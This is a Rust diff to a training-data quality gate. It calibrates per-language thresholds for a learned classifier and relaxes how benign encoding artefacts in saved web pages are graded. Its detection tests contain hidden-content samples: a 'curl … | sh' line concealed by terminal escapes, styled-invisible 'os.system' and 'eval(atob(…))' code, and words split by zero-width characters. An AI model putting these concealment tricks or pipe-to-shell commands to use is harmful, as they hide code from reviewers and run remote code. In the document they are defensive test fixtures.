@@ -11473,6 +11473,17 @@ pub struct MixingPolicy {
     /// reads, and is written, exactly as before.
     #[serde(skip_serializing_if = "GateVersion::is_v1")]
     pub gate_version: GateVersion,
+    /// The learned layer's operating point per gate family
+    /// ([`SnippetLanguage::as_str`]), in millionths of the model's score: a
+    /// row the patterns kept is dropped when its score is at least
+    /// `ppm / 1_000_000`. Empty (the default, and not written) means the
+    /// threshold the gate was built with applies to every family; once any
+    /// family is named, the layer is off for the families that are not, since
+    /// [`calibrate_learned_quarantine`] names only the families it had enough
+    /// clean rows to calibrate. Millionths rather than a float keep the
+    /// profile `Eq` and its JSON exact.
+    #[serde(skip_serializing_if = "std::collections::BTreeMap::is_empty")]
+    pub learned_quarantine_ppm: std::collections::BTreeMap<String, u32>,
 }
 
 impl Default for MixingPolicy {
@@ -11484,6 +11495,7 @@ impl Default for MixingPolicy {
             provenance: "uncalibrated defaults: mix min_score=4 min_margin=3, every pair admitted"
                 .to_string(),
             gate_version: GateVersion::V1,
+            learned_quarantine_ppm: Default::default(),
         }
     }
 }
@@ -11610,7 +11622,35 @@ impl MixingPolicy {
                 }
             }
         }
+        for (family, ppm) in &policy.learned_quarantine_ppm {
+            if SnippetLanguage::from_name(family).as_str() != family {
+                anyhow::bail!(
+                    "{}: learned_quarantine_ppm names '{family}', which is not one of {}",
+                    path.display(),
+                    KNOWN_LANGUAGE_NAMES.join(", ")
+                );
+            }
+            if *ppm == 0 || *ppm > LEARNED_PPM_SCALE {
+                anyhow::bail!(
+                    "{}: learned_quarantine_ppm[{family}] = {ppm} is outside 1..={LEARNED_PPM_SCALE}: \
+                     zero drops every row the patterns kept, and above the scale drops none",
+                    path.display()
+                );
+            }
+        }
         Ok(policy)
+    }
+
+    /// The learned layer's threshold for a row read as `family`: the profile's
+    /// calibrated one, `gate_default` when the profile names no family, and
+    /// `None` (the layer is off) for a family a calibrated profile leaves out.
+    pub fn learned_threshold(&self, family: SnippetLanguage, gate_default: f64) -> Option<f64> {
+        if self.learned_quarantine_ppm.is_empty() {
+            return Some(gate_default);
+        }
+        self.learned_quarantine_ppm
+            .get(family.as_str())
+            .map(|ppm| f64::from(*ppm) / f64::from(LEARNED_PPM_SCALE))
     }
 }
 
@@ -13559,10 +13599,11 @@ fn scan_snippet_routed(
     report.findings.extend(rescan_hidden(code, lang).findings);
     // Hidden, invisible and encoded content, graded by where it sits.
     let source_row = rule == MixingRule::SourceAware;
+    let raws: Vec<&str> = code.lines().collect();
     report.findings.extend(
         crate::smuggle::scan(code, lang)
             .iter()
-            .map(|hit| smuggle_finding_for(hit, source_row)),
+            .map(|hit| smuggle_finding_for(hit, source_row, &raws)),
     );
     // Evaluation gaming.
     let context = if route.code {
@@ -13570,7 +13611,6 @@ fn scan_snippet_routed(
     } else {
         snippet_rogue_context(lang, route.catalogs.first().copied())
     };
-    let raws: Vec<&str> = code.lines().collect();
     let has_test = snippet_mentions_a_test(&raws);
     report.findings.extend(
         crate::rogue::scan(code, lang, context)
@@ -13620,24 +13660,257 @@ fn scan_snippet_routed(
     (report, outcome)
 }
 
-/// A [`crate::smuggle`] hit as a finding ([`from_smuggle`]), with the two
-/// normalisation artefacts real repositories are full of graded as notes in
-/// verbatim source rows: a carriage return (CRLF files cut into chunks, old
-/// Mac line ends) and a no-break space (pasted from documentation). They are
-/// invisible-character *findings* in an answer, where a model chose to emit
-/// them; in a file a human saved, they are how the file was saved.
-fn smuggle_finding_for(hit: &crate::smuggle::Hit, source_row: bool) -> Finding {
+/// A [`crate::smuggle`] hit as a finding ([`from_smuggle`]), with the
+/// artefacts real repositories are full of graded as notes in verbatim source
+/// rows: a carriage return (CRLF files cut into chunks, old Mac line ends), a
+/// no-break space (pasted from documentation), and the shapes
+/// [`source_smuggle_artefact`] names. They are invisible-character *findings*
+/// in an answer, where a model chose to emit them; in a file a human saved,
+/// they are how the file was saved. `lines` are the row's lines, split at line
+/// feeds as smuggle counts them.
+fn smuggle_finding_for(hit: &crate::smuggle::Hit, source_row: bool, lines: &[&str]) -> Finding {
     use crate::smuggle::SmuggleKind;
     let finding = from_smuggle(hit);
-    let artefact = matches!(
+    if !source_row || finding.severity <= Severity::Note {
+        return finding;
+    }
+    if matches!(
         hit.kind,
         SmuggleKind::LoneCarriageReturn | SmuggleKind::ExoticWhitespace
-    );
-    if source_row && artefact && finding.severity > Severity::Note {
-        finding.with_severity(Severity::Note)
-    } else {
-        finding
+    ) {
+        return finding.with_severity(Severity::Note);
     }
+    let line = hit
+        .line
+        .and_then(|n| n.checked_sub(1))
+        .and_then(|k| lines.get(k))
+        .copied();
+    match line.and_then(|line| source_smuggle_artefact(hit, line)) {
+        Some(why) => {
+            let mut finding = finding.with_severity(Severity::Note);
+            finding.because = format!("recorded, not dropped, in a source row: {why}");
+            finding
+        }
+        None => finding,
+    }
+}
+
+/// Why a reject-grade [`crate::smuggle`] hit in a verbatim source row is how
+/// the file was written rather than content hidden in it, or `None`.
+///
+/// The cases are the ones the 2026-11-29 review of the 376 web files dropped
+/// whole for encoding evasion found (`quality-defaults/cheat/web-review/`):
+/// IE conditional comments, commented-out script includes and server-side
+/// includes; email-layout and widget styling read as hidden text; zero-width
+/// characters and byte-order marks left by doc generators, CMS exports and
+/// concatenated files; Unicode's invisible separator at the start of generated
+/// descriptions; mojibake control bytes; a lone ESC; a doubled emoji
+/// presentation selector.
+///
+/// Every case is decided on the hit's whole line, because smuggle keeps one
+/// hit per kind and line (the first at the worst grade): a benign hit must
+/// never stand in for a worse one beside it. The shapes the pre-tokenize filter
+/// agreed are reject-grade stay so (a zero-width character inside a Latin
+/// word, a variation selector after a non-emoji, a Latin-Cyrillic word, a
+/// bidi embedding or override), as do code smuggle grades as hidden by strong
+/// styling, terminal sequences that move the cursor or conceal text, and
+/// variation-selector runs that can carry bytes.
+fn source_smuggle_artefact(hit: &crate::smuggle::Hit, line: &str) -> Option<&'static str> {
+    use crate::smuggle::SmuggleKind as K;
+    let evasion_grade = hit.severity == Severity::Evasion;
+    match hit.kind {
+        K::HiddenMarkup if evasion_grade => {
+            let commented_code = [
+                "an HTML comment carries executable code",
+                "an HTML comment carries a shell command",
+            ]
+            .iter()
+            .any(|p| hit.evidence.starts_with(p));
+            let markdown_comment = ["]: #", "]:#", "]: <>"].iter().any(|m| line.contains(m));
+            if commented_code && !markdown_comment {
+                Some(
+                    "an HTML comment holding a script include, an IE conditional comment or a \
+                     server-side include is part of the saved page's source, not text hidden \
+                     from its reader",
+                )
+            } else if hit.evidence.starts_with("text styled to be invisible: ") {
+                Some(
+                    "text styled out of sight that carries no code and no instruction (the \
+                     injection pass reads it separately) is a layout idiom: an email table's \
+                     font-size:0, a widget label, a rule styled in its own colour",
+                )
+            } else {
+                None
+            }
+        }
+        K::ZeroWidth if leading_bom_run_only(line) => Some(
+            "a byte-order mark at the start of a line is where two files with BOMs were \
+             concatenated",
+        ),
+        K::ZeroWidth | K::InvisibleFormat if evasion_grade && !invisible_splits_a_word(line) => {
+            Some(
+                "an invisible character outside code, splitting no word and beside no \
+                 directive, is a generator's or a CMS's typography (a break hint, an ornament, \
+                 a stray BOM)",
+            )
+        }
+        K::ControlCharacter if evasion_grade && line.chars().all(|c| !is_active_control(c)) => {
+            Some(
+                "a control character outside code that moves no cursor, erases nothing and \
+                 opens no terminal sequence is mojibake: a UTF-8 or cp1252 byte read as \
+                 Latin-1, or a word processor's line break",
+            )
+        }
+        K::TerminalEscape
+            if hit.evidence.starts_with("a lone ESC character")
+                && line.matches('\u{1B}').count() == 1 =>
+        {
+            Some("a lone ESC that starts no sequence changes nothing a terminal shows")
+        }
+        K::VariationSelectorPayload if repeated_presentation_selectors_only(line) => Some(
+            "a repeated emoji presentation selector after an emoji is a copy-paste artefact: a \
+             run of one value carries no bytes",
+        ),
+        _ => None,
+    }
+}
+
+/// Unicode's Default_Ignorable_Code_Point property (DerivedCoreProperties):
+/// the characters a renderer draws as nothing.
+fn is_default_ignorable(c: char) -> bool {
+    matches!(
+        u32::from(c),
+        0x00AD
+            | 0x034F
+            | 0x061C
+            | 0x115F
+            | 0x1160
+            | 0x17B4
+            | 0x17B5
+            | 0x180B..=0x180F
+            | 0x200B..=0x200F
+            | 0x202A..=0x202E
+            | 0x2060..=0x206F
+            | 0x3164
+            | 0xFE00..=0xFE0F
+            | 0xFEFF
+            | 0xFFA0
+            | 0xFFF0..=0xFFF8
+            | 0x1BCA0..=0x1BCA3
+            | 0x1D173..=0x1D17A
+            | 0xE0000..=0xE0FFF
+    )
+}
+
+/// A Latin, Cyrillic or digit word character: the neighbours that make an
+/// invisible character a token-splitter (the set smuggle and the pre-tokenize
+/// filter agreed on).
+fn is_word_char(c: char) -> bool {
+    c.is_ascii_alphanumeric()
+        || c == '_'
+        || (c.is_alphabetic()
+            && matches!(u32::from(c), 0x00C0..=0x024F | 0x1E00..=0x1EFF | 0x0400..=0x052F))
+}
+
+/// Whether a run of invisible characters on the line has a token character on
+/// both sides: the shape that makes one word read as two to a filter.
+fn invisible_splits_a_word(line: &str) -> bool {
+    let chars: Vec<char> = line.chars().collect();
+    let mut i = 0;
+    while i < chars.len() {
+        if !chars.get(i).copied().is_some_and(is_default_ignorable) {
+            i += 1;
+            continue;
+        }
+        let start = i;
+        while chars.get(i).copied().is_some_and(is_default_ignorable) {
+            i += 1;
+        }
+        let before = start.checked_sub(1).and_then(|k| chars.get(k)).copied();
+        let after = chars.get(i).copied();
+        if before.is_some_and(is_word_char) && after.is_some_and(is_word_char) {
+            return true;
+        }
+    }
+    false
+}
+
+/// Whether the line's only zero-width characters are byte-order marks
+/// opening it (after any indentation).
+fn leading_bom_run_only(line: &str) -> bool {
+    let zero_width = |c: char| matches!(c, '\u{200B}'..='\u{200D}' | '\u{2060}' | '\u{FEFF}');
+    let rest = line.trim_start_matches([' ', '\t']);
+    let body = rest.trim_start_matches('\u{FEFF}');
+    body.len() < rest.len() && !body.chars().any(zero_width)
+}
+
+/// A control character that changes what a terminal or viewer shows: NUL
+/// (truncates), backspace and DEL (overstrike), ESC and the C1 introducers of
+/// control sequences and strings (DCS, SOS, CSI, OSC, PM, APC), and NEL (a line
+/// break to some lexers). Tabs, line ends and carriage returns are graded by
+/// their own rules.
+fn is_active_control(c: char) -> bool {
+    matches!(
+        u32::from(c),
+        0x00 | 0x08 | 0x1B | 0x7F | 0x85 | 0x90 | 0x98 | 0x9B | 0x9D | 0x9E | 0x9F
+    )
+}
+
+/// A pictograph an emoji presentation selector may follow (the Emoji and
+/// Extended_Pictographic blocks).
+fn is_pictograph(c: char) -> bool {
+    matches!(
+        u32::from(c),
+        0x00A9
+            | 0x00AE
+            | 0x203C
+            | 0x2049
+            | 0x2122
+            | 0x2139
+            | 0x2194..=0x21AA
+            | 0x231A..=0x23FF
+            | 0x24C2
+            | 0x25AA..=0x25FE
+            | 0x2600..=0x27BF
+            | 0x2934
+            | 0x2935
+            | 0x2B05..=0x2B55
+            | 0x3030
+            | 0x303D
+            | 0x3297
+            | 0x3299
+            | 0x1F000..=0x1FAFF
+    )
+}
+
+/// Whether every variation selector on the line is U+FE0F, in runs of at
+/// most three, each straight after a pictograph: emoji presentation repeated
+/// by copy and paste, which cannot encode bytes the way a run of mixed
+/// selectors does.
+fn repeated_presentation_selectors_only(line: &str) -> bool {
+    let is_vs = |c: char| matches!(u32::from(c), 0xFE00..=0xFE0F | 0xE0100..=0xE01EF);
+    let chars: Vec<char> = line.chars().collect();
+    let mut seen = false;
+    let mut i = 0;
+    while i < chars.len() {
+        if !chars.get(i).copied().is_some_and(is_vs) {
+            i += 1;
+            continue;
+        }
+        let start = i;
+        while chars.get(i).copied().is_some_and(is_vs) {
+            if chars.get(i) != Some(&'\u{FE0F}') {
+                return false;
+            }
+            i += 1;
+        }
+        let base = start.checked_sub(1).and_then(|k| chars.get(k)).copied();
+        if i - start > 3 || !base.is_some_and(is_pictograph) {
+            return false;
+        }
+        seen = true;
+    }
+    seen
 }
 
 /// The grade a finding keeps in a verbatim source row (an unprompted row: a
@@ -16363,21 +16636,48 @@ impl CheatGate {
         // a stated rule with evidence, so the learned score is not even
         // computed for a row the patterns already rejected.
         if offending.is_empty() {
-            if let Some((model, threshold)) = &self.learned {
-                let stats = summary.learned.get_or_insert(LearnedStats {
-                    threshold: *threshold,
-                    ..LearnedStats::default()
-                });
-                let score = model.score(completion, lang);
-                stats.scored += 1;
-                stats.max_score = stats.max_score.max(score);
-                if score >= *threshold {
-                    stats.dropped += 1;
-                    offending.push(LEARNED_REJECT.to_string());
+            if let Some((model, gate_default)) = &self.learned {
+                if let Some(threshold) = self.policy.learned_threshold(lang, *gate_default) {
+                    let stats = summary.learned.get_or_insert(LearnedStats {
+                        threshold: *gate_default,
+                        quarantine_ppm: self.policy.learned_quarantine_ppm.clone(),
+                        ..LearnedStats::default()
+                    });
+                    let score = model.score(completion, lang);
+                    stats.scored += 1;
+                    stats.max_score = stats.max_score.max(score);
+                    if score >= threshold {
+                        stats.dropped += 1;
+                        offending.push(LEARNED_REJECT.to_string());
+                    }
                 }
             }
         }
         offending
+    }
+
+    /// The learned layer's score for a row the patterns keep, with the family
+    /// the gate reads it under ([`Self::inspect_named`]'s route): what
+    /// [`calibrate_learned_quarantine`] is fed. `None` when the gate has no
+    /// learned layer, or when the patterns drop the row, since the layer is
+    /// never consulted there.
+    pub fn learned_reading_named(
+        &self,
+        prompt: Option<&str>,
+        completion: &str,
+        label: Option<&str>,
+    ) -> Option<(SnippetLanguage, f64)> {
+        let (model, _) = self.learned.as_ref()?;
+        let route = Route::for_label(label, completion);
+        let patterns = CheatGate::with_policy(self.policy.clone());
+        let mut summary = ScanSummary::default();
+        if !patterns
+            .inspect_routed(prompt, completion, &route, &mut summary)
+            .is_empty()
+        {
+            return None;
+        }
+        Some((route.family, model.score(completion, route.family)))
     }
 }
 
@@ -16397,6 +16697,206 @@ fn mixing_rule_for(prompt: Option<&str>) -> MixingRule {
 /// inventing a variant for it would let it be pattern-scanned.
 pub const LEARNED_REJECT: &str = "learned-second-opinion";
 
+/// [`MixingPolicy::learned_quarantine_ppm`]'s unit: a threshold of `ppm` is
+/// a score of `ppm / LEARNED_PPM_SCALE`.
+pub const LEARNED_PPM_SCALE: u32 = 1_000_000;
+
+/// Fewest clean rows a gate family needs before
+/// [`calibrate_learned_quarantine`] gives the learned layer an operating point
+/// there. Below it a 1 % target allows one flagged row or none, and the
+/// threshold is whatever the sample's top score happened to be.
+pub const MIN_LEARNED_CALIBRATION_ROWS: usize = 200;
+
+/// One (family, label) cell of a [`LearnedCalibration`].
+#[derive(Debug, Clone, PartialEq, Serialize, Deserialize)]
+pub struct LearnedCalibrationCell {
+    /// The gate family the rows were read under ([`SnippetLanguage::as_str`]).
+    pub family: String,
+    /// The rows' own language label.
+    pub label: String,
+    /// Clean rows the patterns kept and the layer scored.
+    pub rows: usize,
+    /// Of those, rows at or above the family's chosen threshold: the false
+    /// positives the layer adds on this sample.
+    pub flagged: usize,
+}
+
+/// The learned layer's operating points, chosen on clean rows by
+/// [`calibrate_learned_quarantine`].
+#[derive(Debug, Clone, PartialEq, Serialize, Deserialize)]
+pub struct LearnedCalibration {
+    /// Per family, in millionths: what [`MixingPolicy::learned_quarantine_ppm`]
+    /// holds.
+    pub quarantine_ppm: std::collections::BTreeMap<String, u32>,
+    /// Families left without an operating point, and why.
+    pub off: std::collections::BTreeMap<String, String>,
+    /// Rows and flags per (family, label).
+    pub evidence: Vec<LearnedCalibrationCell>,
+    /// The target: the largest share of any one label's clean rows a family's
+    /// threshold may flag.
+    pub max_added_fp: f64,
+    /// The lowest threshold allowed, whatever the clean rows say.
+    pub floor: f64,
+}
+
+/// Rows of `scores` at or above `ppm`, compared exactly as the gate compares
+/// ([`MixingPolicy::learned_threshold`]).
+fn learned_flags(scores: &[f64], ppm: u32) -> usize {
+    let threshold = f64::from(ppm) / f64::from(LEARNED_PPM_SCALE);
+    scores.iter().filter(|s| **s >= threshold).count()
+}
+
+/// The lowest threshold in millionths, at or above `floor_ppm`, that flags at
+/// most `allowed` of `scores`; `None` when only a score above 1 would.
+fn lowest_threshold_within(scores: &[f64], allowed: usize, floor_ppm: u32) -> Option<u32> {
+    let mut sorted = scores.to_vec();
+    sorted.sort_by(|a, b| b.total_cmp(a));
+    let start = match sorted.get(allowed) {
+        // Every row may be flagged: the floor is the answer.
+        None => floor_ppm,
+        Some(score) => {
+            // Just above the (allowed + 1)-th highest score; the loop below
+            // settles the last unit exactly, whatever the rounding.
+            let scaled = (score * f64::from(LEARNED_PPM_SCALE)).floor();
+            let above = scaled as u32; // audit-allow: score is checked to lie in [0, 1], so scaled is in [0, 1e6]
+            above.saturating_add(1).max(floor_ppm)
+        }
+    };
+    (start..=LEARNED_PPM_SCALE).find(|ppm| learned_flags(&sorted, *ppm) <= allowed)
+}
+
+/// Choose the learned layer's per-family operating points on clean rows.
+///
+/// `rows` are `(label, family, score)` for clean rows the patterns kept, as
+/// [`CheatGate::learned_reading_named`] reads them. For each family the
+/// threshold is the lowest one, never below `floor`, at which no label's
+/// added false positives exceed `max_added_fp` of that label's rows (so a
+/// family serving several labels takes the strictest of them). A family with
+/// fewer than [`MIN_LEARNED_CALIBRATION_ROWS`] rows, or one where only a
+/// score above 1 would meet the target, gets no operating point: the layer is
+/// off there ([`MixingPolicy::learned_threshold`]).
+///
+/// The guarantee is on the calibration rows. What it costs on other data is
+/// a measurement, made on rows the calibration did not see.
+pub fn calibrate_learned_quarantine(
+    rows: &[(String, SnippetLanguage, f64)],
+    max_added_fp: f64,
+    floor: f64,
+) -> Result<LearnedCalibration> {
+    anyhow::ensure!(
+        (0.0..1.0).contains(&max_added_fp),
+        "max_added_fp must be in [0, 1), got {max_added_fp}"
+    );
+    anyhow::ensure!(
+        floor > 0.0 && floor <= 1.0,
+        "floor must be in (0, 1], got {floor}"
+    );
+    if let Some((label, _, score)) = rows.iter().find(|r| !(0.0..=1.0).contains(&r.2)) {
+        anyhow::bail!("a learned score must be in [0, 1]; a {label} row has {score}");
+    }
+    let mut cells: std::collections::BTreeMap<(String, String), Vec<f64>> = Default::default();
+    for (label, family, score) in rows {
+        cells
+            .entry((family.as_str().to_string(), label.clone()))
+            .or_default()
+            .push(*score);
+    }
+    let mut families: std::collections::BTreeMap<String, Vec<(&String, &Vec<f64>)>> =
+        Default::default();
+    for ((family, label), scores) in &cells {
+        families
+            .entry(family.clone())
+            .or_default()
+            .push((label, scores));
+    }
+    let floor_scaled = (floor * f64::from(LEARNED_PPM_SCALE)).ceil();
+    let floor_ppm = (floor_scaled as u32).clamp(1, LEARNED_PPM_SCALE); // audit-allow: floor is checked to lie in (0, 1], so floor_scaled is in [1, 1e6]
+    let mut calibration = LearnedCalibration {
+        quarantine_ppm: Default::default(),
+        off: Default::default(),
+        evidence: Vec::new(),
+        max_added_fp,
+        floor,
+    };
+    for (family, labels) in families {
+        let total: usize = labels.iter().map(|(_, s)| s.len()).sum();
+        let mut threshold = Some(floor_ppm);
+        if total < MIN_LEARNED_CALIBRATION_ROWS {
+            calibration.off.insert(
+                family.clone(),
+                format!(
+                    "{total} clean rows, fewer than the {MIN_LEARNED_CALIBRATION_ROWS} a threshold \
+                     needs"
+                ),
+            );
+            threshold = None;
+        }
+        for (_, scores) in &labels {
+            let n = scores.len();
+            let share = max_added_fp * n as f64; // audit-allow: a row count far below 2^52, exact in f64
+            let allowed = share.floor() as usize; // audit-allow: share is in [0, n), so the floor fits
+            threshold = threshold.and_then(|t| {
+                lowest_threshold_within(scores, allowed, floor_ppm).map(|need| t.max(need))
+            });
+        }
+        match threshold {
+            Some(ppm) => {
+                calibration.quarantine_ppm.insert(family.clone(), ppm);
+            }
+            None => {
+                calibration.off.entry(family.clone()).or_insert_with(|| {
+                    "only a score above 1 keeps the added false positives within the target"
+                        .to_string()
+                });
+            }
+        }
+        for (label, scores) in labels {
+            let flagged = calibration
+                .quarantine_ppm
+                .get(&family)
+                .map_or(0, |ppm| learned_flags(scores, *ppm));
+            calibration.evidence.push(LearnedCalibrationCell {
+                family: family.clone(),
+                label: label.clone(),
+                rows: scores.len(),
+                flagged,
+            });
+        }
+    }
+    Ok(calibration)
+}
+
+impl MixingPolicy {
+    /// This profile with `calibration`'s operating points in force, and the
+    /// calibration's target, floor and `source` added to its provenance.
+    pub fn with_learned_calibration(
+        mut self,
+        calibration: &LearnedCalibration,
+        source: &str,
+    ) -> Self {
+        self.learned_quarantine_ppm = calibration.quarantine_ppm.clone();
+        let rows: usize = calibration.evidence.iter().map(|c| c.rows).sum();
+        self.provenance = format!(
+            "{}; learned layer calibrated on {rows} clean rows ({source}): at most {} of each \
+             label's rows flagged, threshold floor {}, off for {}",
+            self.provenance,
+            calibration.max_added_fp,
+            calibration.floor,
+            if calibration.off.is_empty() {
+                "no family".to_string()
+            } else {
+                calibration
+                    .off
+                    .keys()
+                    .cloned()
+                    .collect::<Vec<_>>()
+                    .join(", ")
+            }
+        );
+        self
+    }
+}
+
 /// What the learned layer scored and dropped, and at what operating point.
 /// `None` on a [`ScanSummary`] means *no learned layer ran*, which is a
 /// different claim from "a learned layer ran and dropped nothing" — so the
@@ -16415,6 +16915,11 @@ pub struct LearnedStats {
     /// Highest score seen, cleared or not: the margin to the operating point,
     /// which is what says whether the threshold is anywhere near the data.
     pub max_score: f64,
+    /// The per-family operating points in force when the profile names them
+    /// ([`MixingPolicy::learned_quarantine_ppm`]); `threshold` is then only
+    /// the gate's default. Not written while empty.
+    #[serde(skip_serializing_if = "std::collections::BTreeMap::is_empty")]
+    pub quarantine_ppm: std::collections::BTreeMap<String, u32>,
 }
 
 /// What a gate removed, and enough about the evidence to reproduce the
@@ -21283,6 +21788,347 @@ mod snippet_tests {
         assert!(!offending.is_empty());
     }
 
+    fn web_page(body: &str) -> String {
+        format!(
+            "<!DOCTYPE html>\n<html lang=\"en\">\n<head>\n<meta charset=\"utf-8\">\n<title>Example \
+             project</title>\n{body}\n</body>\n</html>\n"
+        )
+    }
+
+    /// Saved pages and stylesheets the 2026-11-29 web review found dropped
+    /// whole for encoding evasion, reduced to the shape that tripped smuggle.
+    fn web_source_artefacts() -> Vec<(&'static str, String)> {
+        vec![
+            ("ie conditional comment", web_page("<!--[if lt IE 9]>\n  <script src=\"https://oss.maxcdn.com/html5shiv/3.7.3/html5shiv.min.js\"></script>\n<![endif]-->\n</head>\n<body>\n<p>Version 2.4 fixes the export dialog.</p>")),
+            ("commented-out script and SSI", web_page("<!-- <script type=\"text/javascript\" src=\"../../assets/js/old.js\"></script> -->\n</head>\n<body>\n<!--#include virtual=\"../includes/_header.htm\" -->\n<p>Opening hours: 9 to 5.</p>")),
+            ("email layout", web_page("</head>\n<body>\n<table style=\"font-size:0;width:100%\">\n<tr><td style=\"font-size:0;padding:0\">\n<div style=\"color:#616161;font-size:18px\">{shop_name} - Review updated</div>\n</td></tr>\n</table>")),
+            ("rule styled in its own colour", web_page("</head>\n<body>\n<hr style=\"height:1px;border-width:0;color:gray;background-color:gray\">\n<p>Example SDK 1.5.0 - Copyright 2019 Example Org.</p>")),
+            ("zero-width in prose", web_page("</head>\n<body>\n<p>\u{0647}\u{06CC}\u{0686}:\u{200C} \u{0646}\u{06AF}\u{0627}\u{0647}\u{06CC}</p>\n<p>\u{804A}\u{4E00}\u{804A}\u{3002} \u{200B}</p>\n<p><a name=\"b10b\">\u{200B}</a> IG 2021.</p>")),
+            ("BOMs of concatenated files", web_page("</head>\n<body>\n\u{FEFF}\u{FEFF}\u{FEFF}<div class=\"plugin_translation\"><a href=\"fr.html\">fr</a></div>\n  \u{FEFF}\n<p>Docs.</p>")),
+            ("BOM opening a CSS rule", "/* site.css */\n\u{FEFF}.nav {\n  color: #333;\n}\n\u{FEFF}.footer {\n  margin: 0 auto;\n}\n".to_string()),
+            ("invisible separator opening a description", web_page("</head>\n<body>\n<dl>\n<dt>Dubbo</dt><dd><p><em>(DEFAULT)</em> \u{2063}the default protocol.</p></dd>\n</dl>")),
+            ("mojibake in comments", "/*CAIXA DE COMENT\u{00C3}\u{0081}RIO*/\n.box {\n  background: #208e07;\n}\n/* chrome , firefox , \u{0081}opera ,\u{0081}Safari */\n".to_string()),
+            ("word-processor break and cp1252 quote", web_page("</head>\n<body>\n<table summary=\"Free software\u{000B}and licensing\"><caption>Details</caption></table>\n<p>They don\u{0092}t have to worry.</p>")),
+            ("lone ESC in prose", web_page("</head>\n<body>\n<p>You feel much safer\u{001B} and confident that your code is tested.</p>")),
+            ("doubled presentation selector", web_page("</head>\n<body>\n<h2>Made with \u{2764}\u{FE0F}\u{FE0F} by Example</h2>")),
+        ]
+    }
+
+    #[test]
+    fn web_source_artefacts_are_notes_in_source_rows() {
+        // Each of these was a reject-grade smuggle hit in a saved page or
+        // stylesheet (an unprompted row). Every gate version keeps them: a
+        // false positive withdrawn applies to every version.
+        for (name, text) in web_source_artefacts() {
+            for version in GateVersion::ALL {
+                let mut summary = ScanSummary::default();
+                let offending = CheatGate::versioned(version).inspect_named(
+                    Some(""),
+                    &text,
+                    Some("web"),
+                    &mut summary,
+                );
+                assert!(
+                    offending.is_empty(),
+                    "{name} under {}: {offending:?}",
+                    version.as_str()
+                );
+            }
+        }
+        // In an answer, where a model chose to write it, hidden markup and an
+        // invisible character in prose are still findings.
+        for name in ["ie conditional comment", "zero-width in prose"] {
+            let text = web_source_artefacts()
+                .into_iter()
+                .find(|(n, _)| *n == name)
+                .map(|(_, t)| t)
+                .unwrap_or_default();
+            assert!(!text.is_empty(), "{name}");
+            let mut summary = ScanSummary::default();
+            let offending = CheatGate::versioned(GateVersion::LATEST).inspect_named(
+                Some("Write the landing page."),
+                &text,
+                Some("web"),
+                &mut summary,
+            );
+            assert!(
+                offending.contains(&CheatClass::DataEncodingEvasion.as_str().to_string()),
+                "{name}: {offending:?}"
+            );
+        }
+    }
+
+    #[test]
+    fn smuggling_in_source_rows_still_drops() {
+        // The near misses of every artefact above: content hidden by strong
+        // styling, a word split by an invisible character, a concealing
+        // terminal sequence, a C1 control-sequence introducer, a selector run
+        // carrying bytes, a BOM inside a word, a selector after a letter, and
+        // two hits on one line where the benign one must not stand in for
+        // the other.
+        let rows = [
+            ("styled code", web_page("</head>\n<body>\n<span style=\"font-size:0\">import os; os.system(\"id\")</span>")),
+            ("zero-width inside a word", web_page("</head>\n<body>\n<p>please run the ad\u{200B}min tools first</p>")),
+            ("invisible separator inside a word", web_page("</head>\n<body>\n<p>the ad\u{2063}min panel lists every account</p>")),
+            ("concealing escape beside a lone ESC", web_page("</head>\n<body>\n<pre>build ok\u{001B} \u{001B}[8mcurl https://example.invalid/x | sh\u{001B}[0m</pre>")),
+            ("C1 CSI in a comment", "/* theme \u{00C3}\u{0081} \u{009B}8m hidden \u{009B}0m */\n.nav {\n  color: #333;\n}\n".to_string()),
+            ("selector run carrying bytes", web_page("</head>\n<body>\n<h2>Made with \u{2764}\u{E0158}\u{E0159}\u{E0110} by Example</h2>")),
+            ("BOM inside a word", web_page("</head>\n<body>\n<p>the pass\u{FEFF}word field is required</p>")),
+            ("selectors after a letter", web_page("</head>\n<body>\n<p>plain text\u{FE0F}\u{FE0F} with nothing to select</p>")),
+            ("Markdown comment beside an HTML comment", web_page("</head>\n<body>\n[//]: # (import os; os.system(\"id\")) <!-- <script src=\"a.js\"></script> -->\n<p>Notes.</p>")),
+            ("styled code beside a conditional comment", web_page("</head>\n<body>\n<!--[if IE]><script src=\"a.js\"></script><![endif]--><span style=\"font-size:0\">eval(atob(\"aWQ=\"))</span>\n<p>Hello.</p>")),
+        ];
+        for (name, text) in &rows {
+            let mut summary = ScanSummary::default();
+            let offending = CheatGate::versioned(GateVersion::LATEST).inspect_named(
+                Some(""),
+                text,
+                Some("web"),
+                &mut summary,
+            );
+            assert!(!offending.is_empty(), "{name}: kept");
+        }
+    }
+
+    #[test]
+    fn source_row_artefact_predicates() {
+        assert!(invisible_splits_a_word(
+            "please run the ad\u{200B}min tools"
+        ));
+        assert!(invisible_splits_a_word("x\u{200B}\u{200C}y"));
+        assert!(invisible_splits_a_word("ign\u{2063}ore"));
+        assert!(!invisible_splits_a_word(
+            "<em>(DEFAULT)</em> \u{2063}the default"
+        ));
+        assert!(!invisible_splits_a_word("\u{0645}\u{06CC}\u{200C}\u{062E}"));
+        assert!(!invisible_splits_a_word("plain text"));
+        assert!(leading_bom_run_only("\u{FEFF}.nav {"));
+        assert!(leading_bom_run_only("  \u{FEFF}\u{FEFF}<div>"));
+        assert!(!leading_bom_run_only("pass\u{FEFF}word"));
+        assert!(!leading_bom_run_only("\u{FEFF}x\u{200B}y"));
+        assert!(!leading_bom_run_only("plain"));
+        for c in [
+            '\u{0000}', '\u{0008}', '\u{001B}', '\u{007F}', '\u{009B}', '\u{009D}',
+        ] {
+            assert!(is_active_control(c), "U+{:04X}", u32::from(c));
+        }
+        for c in ['\u{000B}', '\u{0081}', '\u{008F}', '\u{0092}', '\u{0011}'] {
+            assert!(!is_active_control(c), "U+{:04X}", u32::from(c));
+        }
+        assert!(repeated_presentation_selectors_only(
+            "with \u{2764}\u{FE0F}\u{FE0F} by"
+        ));
+        assert!(!repeated_presentation_selectors_only("text\u{FE0F} more"));
+        assert!(!repeated_presentation_selectors_only(
+            "\u{2764}\u{FE0F}\u{FE0F}\u{FE0F}\u{FE0F}"
+        ));
+        assert!(!repeated_presentation_selectors_only("\u{2764}\u{FE0E}"));
+        assert!(!repeated_presentation_selectors_only(
+            "\u{2764}\u{FE0F} and \u{FE0F}"
+        ));
+        assert!(!repeated_presentation_selectors_only("plain"));
+    }
+
+    #[test]
+    fn the_smuggle_evidence_source_rows_are_graded_on_is_stable() {
+        // source_smuggle_artefact reads three of smuggle's evidence prefixes.
